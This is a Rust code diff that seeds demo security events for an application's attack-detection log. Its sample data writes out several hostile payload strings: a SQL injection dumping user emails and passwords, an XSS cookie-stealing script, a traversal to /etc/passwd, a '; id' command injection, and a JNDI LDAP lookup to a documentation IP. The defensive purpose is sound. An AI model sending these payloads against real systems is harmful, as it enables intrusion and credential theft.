@@ -8,6 +8,9 @@ use crate::models::{SecurityEvent, SecurityEventKind, User};
 const BROWSER: &str =
     "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0 Safari/537.36";
 const SCANNER: &str = "python-requests/2.32";
+const CURL: &str = "curl/8.5.0";
+const SQLMAP: &str = "sqlmap/1.8.4#stable (https://sqlmap.org)";
+const JNDI: &str = "${jndi:ldap://192.0.2.66/a}";
 
 struct Sample<'a> {
     event: SecurityEventKind,
@@ -23,7 +26,7 @@ struct Sample<'a> {
 
 struct Request<'a> {
     method: &'static str,
-    route: &'static str,
+    route: Option<&'static str>,
     impersonator: Option<&'a User>,
 }
 
@@ -33,8 +36,11 @@ impl Request<'_> {
         let mut context = json!({
             "request_id": laravel::str::uuid().simple().to_string(),
             "method": self.method,
-            "route": self.route,
         });
+
+        if let Some(route) = self.route {
+            context["route"] = json!(route);
+        }
 
         if let Some(impersonator) = self.impersonator {
             context["impersonator"] = json!({ "id": impersonator.id, "email": &impersonator.email });
@@ -47,7 +53,16 @@ impl Request<'_> {
 fn http<'a>(method: &'static str, route: &'static str) -> Option<Request<'a>> {
     Some(Request {
         method,
-        route,
+        route: Some(route),
+        impersonator: None,
+    })
+}
+
+/// For signature matches, which are recorded before routing.
+fn unrouted<'a>(method: &'static str) -> Option<Request<'a>> {
+    Some(Request {
+        method,
+        route: None,
         impersonator: None,
     })
 }
@@ -55,7 +70,7 @@ fn http<'a>(method: &'static str, route: &'static str) -> Option<Request<'a>> {
 fn impersonated<'a>(method: &'static str, route: &'static str, impersonator: &'a User) -> Option<Request<'a>> {
     Some(Request {
         method,
-        route,
+        route: Some(route),
         impersonator: Some(impersonator),
     })
 }
@@ -243,6 +258,8 @@ pub async fn seed_demo_events(admin: &User, member: &User) -> laravel::Result<()
         });
     }
 
+    samples.extend(attack_samples(admin));
+
     for attempt in 0..5 {
         samples.push(Sample {
             event: SecurityEventKind::AuthLoginFailed,
@@ -295,5 +312,141 @@ fn login_success<'a>(user: &'a User, ip: &'static str, hours_ago: i64) -> Sample
         hours_ago,
         metadata: json!({}),
         request: http("POST", "/login"),
+    }
+}
+
+/// One demo event per attack kind, from documentation IP ranges.
+fn attack_samples(admin: &User) -> Vec<Sample<'_>> {
+    vec![
+        signature(
+            SecurityEventKind::AttackProbe,
+            "198.51.100.23",
+            CURL,
+            2,
+            "path",
+            "/.env",
+            "/.env",
+        ),
+        Sample {
+            event: SecurityEventKind::AttackScan,
+            actor: None,
+            target: None,
+            subject: Some("198.51.100.23".to_owned()),
+            ip: "198.51.100.23",
+            user_agent: CURL,
+            hours_ago: 2,
+            metadata: json!({ "not_found_count": 21, "window_minutes": 5 }),
+            request: http("GET", "/{fallback}"),
+        },
+        signature(
+            SecurityEventKind::AttackSqli,
+            "198.51.100.45",
+            BROWSER,
+            4,
+            "query",
+            "1%27%20union%20select%20email%2Cpassword%20from%20users--",
+            "/posts",
+        ),
+        signature(
+            SecurityEventKind::AttackXss,
+            "198.51.100.45",
+            BROWSER,
+            4,
+            "query",
+            "%3Cscript%3Ealert(document.cookie)%3C%2Fscript%3E",
+            "/posts",
+        ),
+        signature(
+            SecurityEventKind::AttackPathTraversal,
+            "192.0.2.14",
+            CURL,
+            8,
+            "query",
+            "..%2F..%2F..%2Fetc%2Fpasswd",
+            "/users/export",
+        ),
+        signature(
+            SecurityEventKind::AttackCommandInjection,
+            "192.0.2.14",
+            CURL,
+            8,
+            "query",
+            "127.0.0.1%3B%20id",
+            "/posts",
+        ),
+        signature(
+            SecurityEventKind::AttackTemplateInjection,
+            "192.0.2.66",
+            JNDI,
+            9,
+            "user_agent",
+            JNDI,
+            "/login",
+        ),
+        signature(
+            SecurityEventKind::AttackScanner,
+            "192.0.2.80",
+            SQLMAP,
+            11,
+            "user_agent",
+            SQLMAP,
+            "/",
+        ),
+        Sample {
+            event: SecurityEventKind::AttackCredentialStuffing,
+            actor: None,
+            target: None,
+            subject: Some("198.51.100.77".to_owned()),
+            ip: "198.51.100.77",
+            user_agent: SCANNER,
+            hours_ago: 7,
+            metadata: json!({ "distinct_emails": 11, "window_minutes": 10 }),
+            request: http("POST", "/login"),
+        },
+        Sample {
+            event: SecurityEventKind::AttackMaliciousUpload,
+            actor: Some(admin),
+            target: None,
+            subject: Some("users".to_owned()),
+            ip: "192.0.2.201",
+            user_agent: BROWSER,
+            hours_ago: 15,
+            metadata: json!({
+                "table": "users",
+                "filename": "users.csv",
+                "size": 1824,
+                "signature": "php_tag",
+                "note": "Demo data: an administrator account being misused",
+            }),
+            request: http("POST", "/users/import"),
+        },
+    ]
+}
+
+/// A request signature match. `detect_attacks` records before routing, so there is no route.
+fn signature<'a>(
+    event: SecurityEventKind,
+    ip: &'static str,
+    user_agent: &'static str,
+    hours_ago: i64,
+    location: &'static str,
+    excerpt: &'static str,
+    path: &'static str,
+) -> Sample<'a> {
+    Sample {
+        event,
+        actor: None,
+        target: None,
+        subject: Some(path.to_owned()),
+        ip,
+        user_agent,
+        hours_ago,
+        metadata: json!({
+            "rule": event.as_str(),
+            "matches": [event.as_str()],
+            "location": location,
+            "excerpt": excerpt,
+        }),
+        request: unrouted("GET"),
     }
 }
